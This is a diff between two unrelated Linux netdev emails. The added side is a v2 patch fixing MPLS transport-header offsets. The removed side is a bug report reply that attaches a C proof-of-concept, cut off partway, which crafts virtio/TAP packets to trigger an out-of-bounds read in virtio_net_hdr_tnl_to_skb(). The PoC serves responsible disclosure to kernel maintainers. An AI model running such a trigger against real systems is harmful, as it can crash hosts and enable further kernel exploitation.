@@ -1,101 +1,97 @@
-Authentication-Results: smtp.subspace.kernel.org; arc=fail smtp.remote-ip=209.85.215.182
-ARC-Seal: i=2; d=subspace.kernel.org; s=arc20261015; a=rsa-sha256; cv=fail;
-	t=1798053419;
-	b=tgs6WVcPK7b7PsaCoPfu4e8nwhg+yRy7seNGX38U1uMWNyQ85VUpzUXYXLQpLn+1Chu8
-	 45TkbvpN3Oqcx/SPJEF7bm2NLYLrReelKwHwqHkhCvrhZ5wyRtRBiyudMFv/Zb9Pd2Z/T
-	 wF8LpDBH0J59KXF7Y18HNee6AbWQ9NqtwuZ5NO63KQ+6T2AjZgY+Scf0t0LVuCLo44wa+
-	 T6Iq1HjMmfxCzZZN/Px7LghrrIivA/vDZO0L5/L8PGrBBAOk7hqOTy2aH6XVR9jK8BgRy
-	 rxdi8U5dbJrk84pw1AB3Mu+sE2ThKTbwL931J8L49X0PFsLGPT7ydgUq99mmy02q0bg==
-ARC-Message-Signature: i=2; d=subspace.kernel.org; s=arc20261015;
-	a=rsa-sha256; c=relaxed/relaxed; t=1798053419;
+Authentication-Results: smtp.subspace.kernel.org; arc=none smtp.remote-ip=74.125.82.50
+ARC-Seal: i=1; d=subspace.kernel.org; s=arc20261015; a=rsa-sha256; cv=none;
+	t=1798053565;
+	b=gHUSNC+TPvTRgXH7yoPh5Wn5sieoChdt3tA6jJrS3v8klCnJ4iAy88A/NZnDVAyCzbL0
+	 CcKSUZO2MeEqKBBqllRCvQZHODYQyLGRf9bbw/wXtQVl0/1N5DfW5xpJCOiT6K3tNgvsO
+	 Fb3EbMGYYoio+cd+cvS4QJJQaxpuGjo40UMcsWuVnR9rib3BoXV1mca93c9Z8siOs3ko5
+	 C2nlOXNLEpjsn2TLcRjAfBnzXnGuY4WHSV//r+eB+QDEac4/xMFsrOAsxdXlKPTH2YZu9
+	 bYH9Vz2aT1yhrfsQByTYwmXaCNfW37OHjAIrZu1bsGQzWWvxz1fYvVjkMFoQ8lW+G9w==
+ARC-Message-Signature: i=1; d=subspace.kernel.org; s=arc20261015;
+	a=rsa-sha256; c=relaxed/relaxed; t=1798053565;
 	h=DMARC-Filter:Received:DKIM-Signature:X-Google-DKIM-Signature:
-	 X-Forwarded-Encrypted:X-Gm-Message-State:X-Gm-Gg:X-Received:
-	 MIME-Version:References:In-Reply-To:From:Date:X-Gm-Features:
-	 Message-ID:Subject:To:Cc:Content-Type:Content-Transfer-Encoding;
-	bh=1TQ8BTZEGw0syvq5iNUs25FHnDxsd9j/CtGW64DEga0=;
-	b=BignuvK81q/iIYaYCXqx0NAlMWpxAhmvNhfMTYOdJVTIbWGfNwH2m3Hz9tGILSm2bnkN
-	 m8fxgNxZtojXmwC0wo/y24ySJPibVTxZIRhRMyng7A/P9DwxzR8Uj1qdyFuMF1YWa6Td/
-	 mTMItQhHsVRX8ZO2z5vh7EsWoTsxkvsMokmK44k3mi+kIQnG5DmqALQJjlTJHZrTPd5iD
-	 9MV6RbmwKkNdhc5+XKpTQBXlOEVeUhijOYJTm3l1HHltqWdc9Y+LHjihKzaQiS5OANS9S
-	 mJnfoCz15H7Gyh7LY3Q8XdbHm7M7c1gkvxouKnNtjTGNQZGUT02IWZjzLwjK9fUeWqA==
-ARC-Authentication-Results: i=2; smtp.subspace.kernel.org; 
-	dmarc=pass header.from=asu.edu;
-	spf=pass smtp.mailfrom=asu.edu;
-	dkim=pass header.d=asu.edu header.i=@asu.edu header.a=rsa-sha256 header.s=google header.b=jLdNRcxo;
-	arc=fail smtp.remote-ip=209.85.215.182
-Received: from mail-pg1-f182.google.com (mail-pg1-f182.google.com [209.85.215.182])
+	 X-Gm-Message-State:X-Gm-Gg:X-Received:Received:From:To:Cc:Subject:
+	 Date:Message-ID:X-Mailer:MIME-Version:Content-Transfer-Encoding;
+	bh=ZQoH16w/7VGAok+tYxkRabFMqui2zLT6wj6ULA8FhDM=;
+	b=3p3mJvMED3Cdmw9rqZX4vKwr7++azOFFGbENqj9P5K6xBcFHOZg2QY3CtENPrAaW8CuN
+	 cOElZjRsLaTG4RdBp9HHeZsG924HccY5aU+5gk+AAexalC3fLDq0BGIaCHO94ZUHNIH0Y
+	 vudHXmMpOAgRkil4co8+yS+tVooMWoQaEiczK2r5RrJ9ZJIyMknmQOI/mTBwvmNW3clSd
+	 ORF6jWDIDu8qEEY/vrhXyDquw2dtSk6KzbFriuPn3GZN0dn00m+/Tdmfhq0fmU5LJ5yEy
+	 Lj4kOGh0CzJFJvJBh4eZjW/Kw9U2hCiteB8ud/+BJx53megYecnvpgWjebH01uhIuyQ==
+ARC-Authentication-Results: i=1; smtp.subspace.kernel.org; 
+	dmarc=pass header.from=gmail.com;
+	spf=pass smtp.mailfrom=gmail.com;
+	dkim=pass header.d=gmail.com header.i=@gmail.com header.a=rsa-sha256 header.s=20260707 header.b=Dy0ZGEM9;
+	arc=none smtp.remote-ip=74.125.82.50
+Received: from mail-dl1-f50.google.com (mail-dl1-f50.google.com [74.125.82.50])
 	(using TLSv1.3 with cipher TLS_AES_128_GCM_SHA256 (128/128 bits)
 	 key-exchange X25519 server-signature ECDSA (prime256v1) server-digest SHA256)
 	(No client certificate requested)
-	by smtp.subspace.kernel.org (Postfix) with ESMTPS id 1365A606A333
-	for <netdev@vger.kernel.org>; Wed, 23 Dec 2026 19:16:58 +0000 (UTC)
-DMARC-Filter: OpenDMARC Filter v1.4.2 smtp.subspace.kernel.org 1365A606A333
-Authentication-Results: smtp.subspace.kernel.org; dmarc=pass (p=none dis=none) header.from=asu.edu
-Authentication-Results: smtp.subspace.kernel.org; spf=pass smtp.mailfrom=asu.edu
+	by smtp.subspace.kernel.org (Postfix) with ESMTPS id 0FC62606A33B
+	for <netdev@vger.kernel.org>; Wed, 23 Dec 2026 19:19:24 +0000 (UTC)
+DMARC-Filter: OpenDMARC Filter v1.4.2 smtp.subspace.kernel.org 0FC62606A33B
+Authentication-Results: smtp.subspace.kernel.org; dmarc=pass (p=none dis=none) header.from=gmail.com
+Authentication-Results: smtp.subspace.kernel.org; spf=pass smtp.mailfrom=gmail.com
 Authentication-Results: smtp.subspace.kernel.org;
-	dkim=pass (2048-bit key) header.d=asu.edu header.i=@asu.edu header.a=rsa-sha256 header.s=google header.b=jLdNRcxo
-Received: by mail-pg1-f182.google.com with SMTP id 41be03b00d2f7-ce1b8d16c31so1156940a12.1
-        for <netdev@vger.kernel.org>; Wed, 23 Dec 2026 11:16:58 -0800 (PST)
-ARC-Seal: i=1; a=rsa-sha256; t=1798053418; cv=none;
-        d=google.com; s=arc-20260327;
-        b=i0Mq/UKA6uBWEumdRM6KSRQBg1IBqfzg1Xj0wFfOWFy7lIxU3FeTjKJOTlKrPzPpkx
-         N7QJyqRzccbyktW/CSgQeJ2fjUd6ztauI6HLoMPkyXOGDRYrJFkPV+ND2dH1imm5wCfU
-         s01GHh53H/TtJ6UIuqvuTnRk3chjiK+mEX5FIUlpkaju7SycnuG91gTz5ah9vlnLiuyl
-         LEpTkAyOd8KAlj9CeqTmtxGyVnaGYedI+wNU8h81OsUNDTH0pJdbjcaeuWKJzAQFCdAs
-         7VTEkAOZTnQoKSe6bG7Axh0gP3sNf2TJDzuyeT3qrBp/+WFk7pAj1zGafH0AgDS1rRcv
-         zcxw==
-ARC-Message-Signature: i=1; a=rsa-sha256; c=relaxed/relaxed; d=google.com; s=arc-20260327;
-        h=content-transfer-encoding:cc:to:subject:message-id:date:from
-         :in-reply-to:references:mime-version:dkim-signature;
-        bh=1TQ8BTZEGw0syvq5iNUs25FHnDxsd9j/CtGW64DEga0=;
-        fh=Vn64t0ZapTdFIhYLGIagGZhxrR1q/xs7tNQ4jIvwiFY=;
-        b=gIvxJTuzrdvaaRZ0c6kglyyfRCrSeV3Rad727wawXWUwv0r80O7EwV0iexY91aki4i
-         I5bdl6xBao0utmEoWOh/3ON98FyAg5X4AYRqY7PDtIVrVI9I+N7thTaCbs04RR7mJOKD
-         mpRxruKGkrD5JV7emDPDwucDyLY1dh4S5F2kvOvE6OCiiNzWw+8b1kFXuGosuONzs28U
-         w0SXXWVAkeg/DdHiBvKNnelrE1EfI1tunULLyebrK/KOYuOFukc3kCgIiF4RxMP5K9su
-         tN7lJ3tEeVOJmsYy2tcbtPLU7/M03X/d0CDNi7VpGl7O8eqGw0WyHyTjCXS0um/atuCU
-         Kwrg==;
-        darn=vger.kernel.org
-ARC-Authentication-Results: i=1; mx.google.com; arc=none
+	dkim=pass (2048-bit key) header.d=gmail.com header.i=@gmail.com header.a=rsa-sha256 header.s=20260707 header.b=Dy0ZGEM9
+Received: by mail-dl1-f50.google.com with SMTP id a92af1059eb24-1b7839816d1so681681c88.1
+        for <netdev@vger.kernel.org>; Wed, 23 Dec 2026 11:19:24 -0800 (PST)
 DKIM-Signature: v=1; a=rsa-sha256; c=relaxed/relaxed;
-        d=asu.edu; s=google; t=1798053418; x=1798658218; darn=vger.kernel.org;
-        h=content-transfer-encoding:content-type:cc:to:subject:message-id
-         :date:from:in-reply-to:references:mime-version:from:to:cc:subject
-         :date:message-id:reply-to:content-type;
-        bh=1TQ8BTZEGw0syvq5iNUs25FHnDxsd9j/CtGW64DEga0=;
-        b=jLdNRcxoisLMRL1W5azBPCsJ+2ha1UY0FsZTYQwss+EMnoumTdp16nyLqgMBQH28Tp
-         6XurL16QfkykqhOpCS6e2jdsLHULe8bEL3pPQgjUd0x1qELjxpcDTCwJaIO8JZz74P/z
-         CYw39a+y6m8uq87PtG9VU1fEK4MDUDGzOYiojgtqAbGrszEi1yXUtR9OFGqmpqREl7e7
-         aBEdgTVIC2Y4tXtpGCeqolMUnYbpbBooXeRRDFckzQ+ybFgXdKJql85kojylHu+XXAxD
-         AYgRFzhjBkpvAbjkEjYQ0USKD+NDs7/hG5B4iQfluIip8oVN9JufEKCdevAqkhmCrGOx
-         oKjg==
+        d=gmail.com; s=20260707; t=1798053564; x=1798658364; darn=vger.kernel.org;
+        h=content-transfer-encoding:mime-version:message-id:date:subject:cc
+         :to:from:from:to:cc:subject:date:message-id:reply-to:content-type;
+        bh=ZQoH16w/7VGAok+tYxkRabFMqui2zLT6wj6ULA8FhDM=;
+        b=Dy0ZGEM9qQVncyoCyL2YiWmIWvWtkjzb018u43fdExg9kxc9vWs3ZDJ2a9MbWvy2je
+         7Rxiiu0MWbShjyfK/oCTkYIPbYdy5bN2JX4wfsVxKjn7zD1CYW+FxYkbdon3eFi/qIoM
+         H9EVXNfqLLqoM9thTU5b7w8mKmHCCPEH5ibw6Ube522PMnwrNTJmh8tuZjKjhrRBAO1s
+         c/ccNSwlwdOPkKv+R8OXHk6ba9pQnf7xxAB0znXdbcd01Q5AifH26o/0JHG7v9cdEZRI
+         6vqsKM1qOmLri5OLXovOMA16iDPQ/RsUcAyV/rhSML5UKAlxe7mwEw5Y5bNYKWFeBiAv
+         cHtQ==
 X-Google-DKIM-Signature: v=1; a=rsa-sha256; c=relaxed/relaxed;
-        d=1e100.net; s=20260707; t=1798053418; x=1798658218;
-        h=content-transfer-encoding:content-type:cc:to:subject:message-id
-         :date:from:in-reply-to:references:mime-version:x-gm-gg
-         :x-gm-message-state:from:to:cc:subject:date:message-id:reply-to
-         :content-type;
-        bh=1TQ8BTZEGw0syvq5iNUs25FHnDxsd9j/CtGW64DEga0=;
-        b=Cyz7gnT1DpjUezxxMNTvdhMpnyhykyWwwX66ffFZQhadgEWQsxOO5Dr9PF755BEiYr
-         PF3IThIG6YUAJ+a/vsKOc9TFigdtBnZ340rb3JlYv9jRcdMbLGjWaHW8U7OronXi9tH0
-         TbR2F6ViQWrUPVpI+/5KdzrYSrPOuzvbhyZxpmklDHjllSQcYnY5xObiHlG8AQDqvZUe
-         EJBoTWyrMxPSffHRyZijDfjtW/tNlrjv1OluSJN9hktwdCrNyTOLKcXNYq2RIwmxgNKJ
-         iph8nDviibyK6MTMoSG1RS2KTbK+qvjLpU8MktpVAB+cjw40BuXEPK4pVlUYDVG1bZYO
-         069Q==
-X-Forwarded-Encrypted: i=1; AL+hErGDNbtilwYwAmo+QXbVqdlmsh30HU50hzacK6Q53nKJChoVD4knD9D8yaea0TNVjq+97pkOyJU=@vger.kernel.org
-X-Gm-Message-State: AB4q+uGHLEqgXbKtjHPLguEY076CjSiYw4HMm+6KRs0zoZl11Nj41SOr
-	Dg1wxilSs4JPTn9/309gel+h/pfLgaUhNJLoYcbITcdlZ4Y0oQVR3KtbWkan4VBnyiCsl4naYjq
-	zQl/3f3Cpo++ethn8KktVCM0rfKTHNdPlw7DEjVgR
-X-Gm-Gg: AZFdTZdiNk/A3NWl5FARVFeU98Ju1UR70wE3ojDe8rJWFxgnH4+5OdSq/G5O10aUz7m
-	j2Us/4DWt7yjyKNANTSnkvcFdvKiSzr3nawHuEknjd6YaM3YI/K11pIrl4lq6ZtaIuh2wmdO8qB
-	nnWExp0A+y/Dp6oW4baI5f2ehj9RTee0CjCmbJlR12gahite1WyuDIuXTfTmzWNa4Q3+mxkkYbb
-	QQeiFVJCwZZMoUjYL0sWbBpeGQWtIowJDocQ/ncyP81FjkNjxBJvXoAqkoxUNWSFBiOQeusMSC/
-	6kZaHYD7WVpP1hceOeYqmlU7+IpwbrSfGf3yneRx/5Eu0YVw7XqEVUqYKUAQXuGJFRRHvQnImkC
-	x2W3h5BoilU0RiLuTxeqRb1yQ46EvyDyuA03dVwk3+4QN1I28DF0LFA4J0/75kVvr/6VwHlhTxK
-	grUVNzla37aYAh
-X-Received: by 2002:a05:6a20:94ca:b0:426:5005:f8dd with SMTP id
- adf61e73a8af0-430e01b591fmr6525642637.82.1798053418253; Wed, 23 Dec 2026
- 11:16:58 -0800 (PST)
+        d=1e100.net; s=20260707; t=1798053564; x=1798658364;
+        h=content-transfer-encoding:mime-version:message-id:date:subject:cc
+         :to:from:x-gm-gg:x-gm-message-state:from:to:cc:subject:date
+         :message-id:reply-to:content-type;
+        bh=ZQoH16w/7VGAok+tYxkRabFMqui2zLT6wj6ULA8FhDM=;
+        b=eFjE/sSzSgCzbs6js2Tji55PC9asIuW3AZmeGG3uXGya26V5r9vWyDCFdc1cVFp6Zd
+         WueKXZrVsKpNiwHahzzaxzOEFKZkmytNrg8PVUb5J4MN+8ahJnarsg9FekNH2KXuYsi+
+         xXWI3vPitnJMWlNQ324wBuVAQwrJgg5W59CzHMCNrHdCn6waSHZDZlOJOyE1hMWZhwVs
+         QC529C5akklN8kPVDvQa7WBPDDkgC97J6FcnFuehZRnW/Q2R9wcCxDJ3RtrBrh62R0B0
+         S930p7kxmQF1SEQ643/zr20E6WkZy1xzB9wW+MRkVJ6oZzEW7H4rCw9kGQKhp7y35d/5
+         izeg==
+X-Gm-Message-State: AB4q+uHQOd2Q52/KocLji4QJD922A2ElB2GJ6zXxfqUltQm0Djqq58ym
+	qjvdjtohyA9VAJZmkgpevQBM2WqW9VTIcuXKfbEYnJCeZC4Dh0tsUvuA
+X-Gm-Gg: AZFdTZdJtgpd5IiZqxb0tX4DSTHFNuKPwxN3o/vSW7W36kf10yCDX4vjsAn0H8dkxLN
+	G898fto2h9QBNN4WgJVyp4zVaPldntN9fiIaVk/sQmJG5kmj9BG+L6TuqF2k0Ci0Ouc7EsQ3ThS
+	26EFAIXERKJbhzESGLy1cm5cURwskReTr+e5f4bnTlEJ6qp/82bANDXdNgRn9VjE1raQu6q7nRO
+	d2KxH8tCDORJIOtwOEe4yiQu5+q86B2raTQDwEgoQxbeLCFJW4uvLfOnWEY8T43VLSB2t9U6+xJ
+	28qwqXDwKm0tQXaY6MN4Uxk3QpCPnezMgUym5qLLfgPS9NRF0dciaSoMlwVLMVu9xORoM95pguU
+	iN96Szz1qBtlu0JIlq0wfK4ClhYl2ldla1lfiJinB5aYVUrXD06ta4i4JElYM8j2dv7tqJQ1cKo
+	ZQy9zAcAlziZ/8H6tMg6nX/aQf54bhB8TmsMIORaRm3G/1Vy1XhUOKDnfRHLryn01BSeAK7Tmux
+	ZMj0jVzSv9kfsiBZbKWtFnURj2FTDFd7vg/6SYK6wd8gs8OAR6na+UQQ2B1y2iPRi7h8uxtV2yY
+	PdcpdYvb/RFhR2S2iS7uFn7aapF6KvdUB4oBdnd4T7DMT8EknqgJrZ5n7WPs2TnfCJfsEr3MFKK
+	9KsdicPGUDj6pawR8zNLiUDFU
+X-Received: by 2002:a05:7300:434b:b0:38a:7059:7c67 with SMTP id 5a478bee46e88-38b2790a7efmr8689178eec.12.1798053564109;
+        Wed, 23 Dec 2026 11:19:24 -0800 (PST)
+Received: from Terra.tail0ac356.ts.net ([198.176.50.208])
+        by smtp.gmail.com with ESMTPSA id 5a478bee46e88-38d047cd103sm13712366eec.0.2026.12.23.11.19.21
+        (version=TLS1_3 cipher=TLS_AES_256_GCM_SHA384 bits=256/256);
+        Wed, 23 Dec 2026 11:19:23 -0800 (PST)
+From: Weiming Shi <bestswngs@gmail.com>
+To: "David S. Miller" <davem@davemloft.net>,
+	Eric Dumazet <edumazet@google.com>,
+	Jakub Kicinski <kuba@kernel.org>,
+	Paolo Abeni <pabeni@redhat.com>,
+	Simon Horman <horms@kernel.org>
+Cc: netdev@vger.kernel.org,
+	linux-kernel@vger.kernel.org,
+	co+b3e1928dd33a1bd6@bugs.sh,
+	Xiang Mei <xmei5@asu.edu>,
+	Weiming Shi <bestswngs@gmail.com>,
+	stable@vger.kernel.org
+Subject: [PATCH net v2] net: mpls: keep transport offsets valid across label changes
+Date: Wed, 23 Dec 2026 11:19:05 -0800
+Message-ID: <20261223191903.2113888-3-bestswngs@gmail.com>
+X-Mailer: git-send-email 2.56.1
 X-Mailing-List: netdev@vger.kernel.org
 List-Id: <netdev.vger.kernel.org>
 List-Post: <mailto:netdev@vger.kernel.org>
@@ -105,295 +101,138 @@ List-Unsubscribe: <mailto:netdev+unsubscribe@vger.kernel.org>
 List-Owner: <mailto:netdev+owner@vger.kernel.org>
 Precedence: list
 MIME-Version: 1.0
-References: <20261223190548.3010183-1-xmei5@asu.edu> <179805299173.3287.4822257327324137465@kernel.org>
-In-Reply-To: <179805299173.3287.4822257327324137465@kernel.org>
-From: Xiang Mei <xmei5@asu.edu>
-Date: Wed, 23 Dec 2026 12:16:47 -0700
-X-Gm-Features: Aa3M54qnTTAk9EKZM74mGttlzLiR2uXBORMsHgTulkxul9TETfWzzS1yMvkskU4
-Message-ID: <CAPpSM+SjQeBNpgALGG3vKsGUeu5Koawv10t_=4ChE08O6J2PUg@mail.gmail.com>
-Subject: Re: [PATCH net] net: virtio: fix out-of-bounds read in virtio_net_hdr_tnl_to_skb()
-To: netdev-bot+sinfo@kernel.org
-Cc: "Michael S . Tsirkin" <mst@redhat.com>, Jason Wang <jasowangio@gmail.com>, 
-	=?UTF-8?Q?Eugenio_P=C3=A9rez?= <eperezma@redhat.com>, 
-	Xuan Zhuo <xuanzhuo@linux.alibaba.com>, netdev@vger.kernel.org, 
-	virtualization@lists.linux.dev, linux-kernel@vger.kernel.org, 
-	co+f9eeccae9ffdde11@bugs.sh, stable@vger.kernel.org
-Content-Type: text/plain; charset="UTF-8"
-Content-Transfer-Encoding: quoted-printable
+Content-Transfer-Encoding: 8bit
 
-On Wed, Dec 23, 2026 at 12:09=E2=80=AFPM <netdev-bot+sinfo@kernel.org> wrot=
-e:
->
-> Hi!
->
-> This is an automated message. This series looks like a fix, but its
-> commit messages seem to be missing some information:
->
->  - How the issue was discovered, e.g. hit in production, hit during
->    development, syzbot report, manual code inspection, LLM or static
->    analysis tool scan.
->
+skb_mpls_push(), skb_mpls_pop() and mpls_forward() move
+skb->network_header across MPLS label changes without updating a
+transport_header that sat at or before the affected network header.
+Commit 35d2d6e5ac0d ("net: reject a negative TCP header offset in
+qdisc_pkt_len_segs_init()") stopped the negative-offset TCP read there,
+but stale transport offsets still fall behind network_header or
+skb->data and underflow unsigned header-length calculations in non-TCP
+qdisc_pkt_len_segs_init() and skb_gso_network_seglen(). In addition,
+skb_mpls_pop() and mpls_forward() accepted encapsulated GSO skbs even
+though simultaneous tunnel and MPLS GSO is unsupported.
 
-Hi maintainers,
+Align outer transport headers at or before the affected network header
+with its new position while preserving valid later L4 offsets, refresh
+mac_len in skb_mpls_pop(), and reject encapsulated GSO skbs in
+skb_mpls_pop() and mpls_forward() without dropping non-GSO encapsulated
+MPLS packets.
 
-This issue is hit with a PoC generated by agents on a recent stock
-kernel (fe6ff8d5d675c01793b9f051d16055dd4aa75244). I traced the cause
-of the bug and wrote the patch with an LLM's help.
+Fixes: 0189197f4416 ("mpls: Basic routing support")
+Fixes: 48d2ab609b6b ("net: mpls: Fixups for GSO")
+Fixes: 8822e270d697 ("net: core: move push MPLS functionality from OvS to core helper")
+Fixes: ed246cee09b9 ("net: core: move pop MPLS functionality from OvS to core helper")
+Cc: stable@vger.kernel.org
+Reported-by: <co+b3e1928dd33a1bd6@bugs.sh>
+Signed-off-by: Weiming Shi <bestswngs@gmail.com>
+---
+v2:
+  - Apply the same transport_header and encapsulated-GSO adjustments in
+    mpls_forward() (Sashiko).
+  - Narrow the encapsulation check in skb_mpls_pop() and mpls_forward()
+    to skb->encapsulation && skb_is_gso(skb) so non-GSO encapsulated MPLS
+    packets are not dropped (Sashiko).
+  - Rebase onto net/main and update the commit message after commit
+    35d2d6e5ac0d ("net: reject a negative TCP header offset in
+    qdisc_pkt_len_segs_init()").
+  - v1: https://lore.kernel.org/netdev/20261011041436.1424222-2-bestswngs@gmail.com/
+ net/core/skbuff.c  | 13 +++++++++++++
+ net/mpls/af_mpls.c | 12 ++++++++++++
+ 2 files changed, 25 insertions(+)
 
-The patch compiles with no complaints and stops the crash against the
-original PoC.
+diff --git a/net/core/skbuff.c b/net/core/skbuff.c
+index 5562950060c8..82f861f064cb 100644
+--- a/net/core/skbuff.c
++++ b/net/core/skbuff.c
+@@ -7105,6 +7105,7 @@ int skb_mpls_push(struct sk_buff *skb, __be32 mpls_lse, __be16 mpls_proto,
+ 		  int mac_len, bool ethernet)
+ {
+ 	struct mpls_shim_hdr *lse;
++	bool trans_update;
+ 	int err;
+ 
+ 	if (unlikely(!eth_p_mpls(mpls_proto)))
+@@ -7123,11 +7124,15 @@ int skb_mpls_push(struct sk_buff *skb, __be32 mpls_lse, __be16 mpls_proto,
+ 		skb_set_inner_protocol(skb, skb->protocol);
+ 	}
+ 
++	trans_update = skb_transport_header_was_set(skb) &&
++		       skb->transport_header <= skb->network_header;
+ 	skb_push(skb, MPLS_HLEN);
+ 	memmove(skb_mac_header(skb) - MPLS_HLEN, skb_mac_header(skb),
+ 		mac_len);
+ 	skb_reset_mac_header(skb);
+ 	skb_set_network_header(skb, mac_len);
++	if (trans_update)
++		skb->transport_header = skb->network_header;
+ 	skb_reset_mac_len(skb);
+ 
+ 	lse = mpls_hdr(skb);
+@@ -7162,6 +7167,10 @@ int skb_mpls_pop(struct sk_buff *skb, __be16 next_proto, int mac_len,
+ 	if (unlikely(!eth_p_mpls(skb->protocol)))
+ 		return 0;
+ 
++	/* Networking stack does not allow simultaneous Tunnel and MPLS GSO. */
++	if (unlikely(skb->encapsulation && skb_is_gso(skb)))
++		return -EINVAL;
++
+ 	err = skb_ensure_writable(skb, mac_len + MPLS_HLEN);
+ 	if (unlikely(err))
+ 		return err;
+@@ -7173,6 +7182,10 @@ int skb_mpls_pop(struct sk_buff *skb, __be16 next_proto, int mac_len,
+ 	__skb_pull(skb, MPLS_HLEN);
+ 	skb_reset_mac_header(skb);
+ 	skb_set_network_header(skb, mac_len);
++	if (skb_transport_header_was_set(skb) &&
++	    skb->transport_header <= skb->network_header)
++		skb->transport_header = skb->network_header;
++	skb_reset_mac_len(skb);
+ 
+ 	if (ethernet && mac_len >= ETH_HLEN) {
+ 		struct ethhdr *hdr;
+diff --git a/net/mpls/af_mpls.c b/net/mpls/af_mpls.c
+index e2e5da8d757b..24f500e4f86b 100644
+--- a/net/mpls/af_mpls.c
++++ b/net/mpls/af_mpls.c
+@@ -400,6 +400,9 @@ static int mpls_forward(struct sk_buff *skb, struct net_device *dev,
+ 	if (skb->pkt_type != PACKET_HOST)
+ 		goto err;
+ 
++	if (unlikely(skb->encapsulation && skb_is_gso(skb)))
++		goto err;
++
+ 	if ((skb = skb_share_check(skb, GFP_ATOMIC)) == NULL)
+ 		goto err;
+ 
+@@ -425,6 +428,9 @@ static int mpls_forward(struct sk_buff *skb, struct net_device *dev,
+ 	/* Pop the label */
+ 	skb_pull(skb, sizeof(*hdr));
+ 	skb_reset_network_header(skb);
++	if (skb_transport_header_was_set(skb) &&
++	    skb->transport_header <= skb->network_header)
++		skb->transport_header = skb->network_header;
+ 
+ 	skb_orphan(skb);
+ 
+@@ -465,10 +471,16 @@ static int mpls_forward(struct sk_buff *skb, struct net_device *dev,
+ 		if (!mpls_egress(net, rt, skb, dec))
+ 			goto err;
+ 	} else {
++		bool trans_update;
+ 		bool bos;
+ 		int i;
++
++		trans_update = skb_transport_header_was_set(skb) &&
++			       skb->transport_header <= skb->network_header;
+ 		skb_push(skb, new_header_size);
+ 		skb_reset_network_header(skb);
++		if (trans_update)
++			skb->transport_header = skb->network_header;
+ 		/* Push the new labels */
+ 		hdr = mpls_hdr(skb);
+ 		bos = dec.bos;
+-- 
+2.56.1
 
-The PoC is attached to this email for your reference. Please let me
-know if it's not the proper way to share the PoC. The intended crash
-is attached to the commit message.
-
-Thanks,
-Xiang
-
-```c
-#define _GNU_SOURCE
-#include <stdio.h>
-#include <stdlib.h>
-#include <string.h>
-#include <unistd.h>
-#include <fcntl.h>
-#include <errno.h>
-#include <sched.h>
-#include <grp.h>
-#include <sys/ioctl.h>
-#include <sys/prctl.h>
-#include <sys/stat.h>
-#include <sys/types.h>
-
-#define TUNSETIFF        _IOW('T', 202, int)
-#define TUNSETVNETHDRSZ  _IOW('T', 216, int)
-#define TUNSETVNETLE     _IOW('T', 220, int)
-#define TUNSETVNETBE     _IOW('T', 222, int)
-
-#define IFF_TAP_       0x0002
-#define IFF_NO_PI_     0x1000
-#define IFF_VNET_HDR_  0x4000
-
-struct ifreq_ {
-char  name[16];
-short flags;
-char  pad[22];
-};
-
-#define VNET_HDR_SZ 24
-
-#define VIRTIO_NET_HDR_F_NEEDS_CSUM        1
-#define VIRTIO_NET_HDR_GSO_UDP_L4          5
-#define VIRTIO_NET_HDR_GSO_UDP_TUNNEL_IPV4 0x20
-
-
-#define CSUM_START_B0 0xff
-#define CSUM_START_B1 0x0d
-#define CSUM_START_LE ((CSUM_START_B1 << 8) | CSUM_START_B0)  /* 3583  */
-#define CSUM_START_BE ((CSUM_START_B0 << 8) | CSUM_START_B1)  /* 65293 */
-
-/* csum_offset bytes {0x06, 0x00}: LE =3D 6 =3D=3D offsetof(struct udphdr, =
-check),
- * which the SKB_GSO_UDP_L4 branch of __virtio_net_hdr_to_skb() insists on.
- * BE =3D 0x0600 =3D 1536 and only inflates the demanded hdr_len. */
-#define CSUM_OFF_B0 0x06
-#define CSUM_OFF_B1 0x00
-#define CSUM_OFF_BE ((CSUM_OFF_B0 << 8) | CSUM_OFF_B1)        /* 1536 */
-
-/* __tun_vnet_hdr_get() recomputes hdr_len in the caller's (big-endian) ord=
-er
- * and refuses the write unless that many payload bytes follow. */
-#define MIN_FRAME (CSUM_START_BE + CSUM_OFF_BE + 2)           /* 66831 */
-#define FRAME_LEN (MIN_FRAME + 9)                             /* 66840 */
-
-#define OUTER_TH 34  /* ETH_HLEN + sizeof(struct iphdr) */
-
-static unsigned char pkt[VNET_HDR_SZ + FRAME_LEN];
-
-static void build(unsigned int inner_nh)
-{
-unsigned char *h =3D pkt, *f =3D pkt + VNET_HDR_SZ, *ip, *udp;
-
-memset(pkt, 0, sizeof(pkt));
-
-/* ---- vnet header ---- */
-h[0]  =3D VIRTIO_NET_HDR_F_NEEDS_CSUM;
-h[1]  =3D VIRTIO_NET_HDR_GSO_UDP_L4 | VIRTIO_NET_HDR_GSO_UDP_TUNNEL_IPV4;
-h[2]  =3D 0x00; h[3] =3D 0x00;            /* hdr_len: max()'d away */
-h[4]  =3D 0x10; h[5] =3D 0x27;            /* gso_size, LE =3D 10000 */
-h[6]  =3D CSUM_START_B0; h[7] =3D CSUM_START_B1;
-h[8]  =3D CSUM_OFF_B0;   h[9] =3D CSUM_OFF_B1;
-h[20] =3D OUTER_TH & 0xff;  h[21] =3D (OUTER_TH >> 8) & 0xff;
-h[22] =3D inner_nh & 0xff;  h[23] =3D (inner_nh >> 8) & 0xff;
-
-/* ---- frame: eth / ipv4 / udp, so virtio_net_tnl_offsets_ok() agrees
-*      the outer transport header really sits at OUTER_TH ---- */
-memset(f, 0xaa, 6);
-memset(f + 6, 0xbb, 6);
-f[12] =3D 0x08; f[13] =3D 0x00;            /* ETH_P_IP */
-
-ip =3D f + 14;
-ip[0] =3D 0x45;                          /* v4, ihl 5 */
-ip[2] =3D ((FRAME_LEN - 14) >> 8) & 0xff;
-ip[3] =3D (FRAME_LEN - 14) & 0xff;
-ip[6] =3D 0x00; ip[7] =3D 0x00;            /* frag_off =3D 0: not a fragmen=
-t */
-ip[8] =3D 64;                            /* ttl */
-ip[9] =3D 17;                            /* IPPROTO_UDP */
-ip[12] =3D 10; ip[13] =3D 0; ip[14] =3D 0; ip[15] =3D 1;
-ip[16] =3D 10; ip[17] =3D 0; ip[18] =3D 0; ip[19] =3D 2;
-
-udp =3D f + OUTER_TH;
-udp[0] =3D 0x12; udp[1] =3D 0x34;
-udp[2] =3D 0x12; udp[3] =3D 0x35;
-udp[4] =3D 0x00; udp[5] =3D 0x08;
-
-memset(f + OUTER_TH + 8, 0x41, FRAME_LEN - OUTER_TH - 8);
-}
-
-static int wr(const char *path, const char *val)
-{
-int fd =3D open(path, O_WRONLY);
-int r;
-
-if (fd < 0)
-return -1;
-r =3D write(fd, val, strlen(val));
